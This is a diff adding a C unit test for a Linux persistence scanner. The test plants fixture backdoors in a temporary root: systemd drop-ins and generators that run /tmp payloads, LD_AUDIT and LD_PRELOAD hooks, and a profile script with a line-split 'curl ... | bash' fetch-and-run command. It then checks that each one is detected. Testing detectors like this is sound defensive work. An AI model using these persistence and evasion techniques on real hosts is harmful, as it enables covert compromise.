@@ -314,6 +314,69 @@ static void test_sshd_config(void) {
     TEST_PASS("test_sshd_config");
 }
 
+static void test_systemd_dropins_generators(void) {
+    TEST_START("test_systemd_dropins_generators");
+    make_root();
+    /* Stock: getty drop-in, a jemalloc database tune-up, a masked and an empty generator, a vendor generator. */
+    write_file("/usr/lib/systemd/system/getty@.service.d/noclear.conf",
+               "[Service]\nExecStart=\nExecStart=-/sbin/agetty -o '-p -- \\\\u' \\\n  --noclear - $TERM\n");
+    write_file("/etc/systemd/system/mongod.service.d/jemalloc.conf",
+               "[Service]\nEnvironment=\"LD_PRELOAD=/usr/lib/x86_64-linux-gnu/libjemalloc.so.2\"\n");
+    write_file("/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", "\x7f" "ELF jemalloc");
+    write_file("/etc/systemd/system-generators/empty", "");
+    write_file("/usr/lib/systemd/system-generators/systemd-fstab-generator", "\x7f" "ELF fstab");
+    write_file("/etc/profile.d/clean.sh", "unset LD_AUDIT\nexport LD_AUDIT=\"\"\n# LD_AUDIT=/x.so\n");
+    char masked[160];
+    snprintf(masked, sizeof(masked), "%s/etc/systemd/system-generators/masked", g_root);
+    ASSERT_INT_EQ(symlink("/dev/null", masked), 0, "Mask a generator");
+
+    /* Backdoors, some split with '\' so no single line shows them. */
+    write_file("/etc/systemd/system/sshd.service.d/override.conf", "[Service]\nExecStartPre=/tmp/.x/payload\n");
+    write_file("/etc/systemd/system/evil.service",
+               "[Service]\nEnvironment=LD_AUDIT=/tmp/.evil.so\nExecStart=/usr/bin/env \\\n  /dev/shm/.k\n");
+    write_file("/etc/profile.d/audit.sh", "export LD_AUDIT=/tmp/.evil.so\ncur\\\nl -s http://x/a | bash\n");
+    write_file("/etc/environment", "LD_AUDIT=/var/tmp/.a.so\n");
+    write_file("/etc/systemd/system-generators/rk-gen", "#!/bin/sh\n/tmp/.g/drop \"$1\"\n");
+    write_file("/usr/local/lib/systemd/system-generators/admin-gen", "#!/bin/sh\necho hi\n");
+    write_file("/etc/systemd/system-generators/elf-gen", "\x7f" "ELF hooks by diamorphine");
+    write_file("/etc/systemd/system/redis.service.d/q.conf",
+               "[Service]\nEnvironment = \"LD_PRELOAD=/usr/lib/x86_64-linux-gnu/libjemalloc.so.2 /tmp/.q.so\"\n");
+    write_file("/etc/systemd/system/esc.service", "[Service]\nEnvironment=A=b\\\\\nExecStart=/tmp/.esc\n");
+    char lnk[160];
+    snprintf(lnk, sizeof(lnk), "%s/etc/systemd/system-generators/lnk", g_root);
+    ASSERT_INT_EQ(symlink("/tmp/.g/link-gen", lnk), 0, "Link a generator to a temp path");
+    snprintf(lnk, sizeof(lnk), "%s/etc/systemd/system-generators/gone", g_root);
+    ASSERT_INT_EQ(symlink("../../../opt/gone-gen", lnk), 0, "Link a generator to a missing program");
+    write_file("/etc/systemd/system/aud.service", "[Service]\nEnvironment=LD_AUDIT=\"/tmp/.aud.so\"\n");
+
+    preload_scan_result_t res;
+    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    remove_tree();
+
+    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    static const want_t want[] = {
+        { "PERSIST_SYSTEMD_PRELOAD", "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", SEVERITY_MEDIUM },
+        { "PERSIST_SYSTEMD_EXEC", "/tmp/.x/payload", SEVERITY_CRITICAL },
+        { "PERSIST_SYSTEMD_PRELOAD", "/tmp/.evil.so", SEVERITY_CRITICAL },
+        { "PERSIST_SYSTEMD_EXEC", "/dev/shm/.k", SEVERITY_CRITICAL },
+        { "PERSIST_SHELL_PROFILE", "/tmp/.evil.so", SEVERITY_CRITICAL },
+        { "PERSIST_SHELL_PROFILE", "", SEVERITY_CRITICAL },
+        { "PRELOAD_ENV_HOOK", "/var/tmp/.a.so", SEVERITY_CRITICAL },
+        { "PERSIST_SYSTEMD_GENERATOR", "/tmp/.g/drop", SEVERITY_CRITICAL },
+        { "PERSIST_SYSTEMD_GENERATOR", "/usr/local/lib/systemd/system-generators/admin-gen", SEVERITY_MEDIUM },
+        { "PERSIST_SYSTEMD_GENERATOR", "/etc/systemd/system-generators/elf-gen", SEVERITY_MEDIUM },
+        { "PERSIST_SYSTEMD_PRELOAD", "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", SEVERITY_MEDIUM },  // redis
+        { "PERSIST_SYSTEMD_PRELOAD", "/tmp/.q.so", SEVERITY_CRITICAL },  // same quoted value as jemalloc
+        { "PERSIST_SYSTEMD_EXEC", "/tmp/.esc", SEVERITY_CRITICAL },      // an escaped backslash ends the line
+        { "PERSIST_SYSTEMD_GENERATOR", "/tmp/.g/link-gen", SEVERITY_CRITICAL },
+        { "PERSIST_SYSTEMD_GENERATOR", "../../../opt/gone-gen", SEVERITY_MEDIUM },
+        { "PERSIST_SYSTEMD_PRELOAD", "/tmp/.aud.so", SEVERITY_CRITICAL },
+        { "BOOTO_YARA_LINUX_ROOTKIT_FAMILY", "", SEVERITY_HIGH },
+    };
+    expect_findings(&res, want, sizeof(want) / sizeof(want[0]));
+    TEST_PASS("test_systemd_dropins_generators");
+}
+
 static void test_modprobe_install_hook(void) {
     TEST_START("test_modprobe_install_hook");
     make_root();
@@ -747,6 +810,7 @@ int main(void) {
     test_intermediate_symlinks_in_root();
     test_pam_stacks();
     test_sshd_config();
+    test_systemd_dropins_generators();
     TEST_SUMMARY();
     return 0;
 }
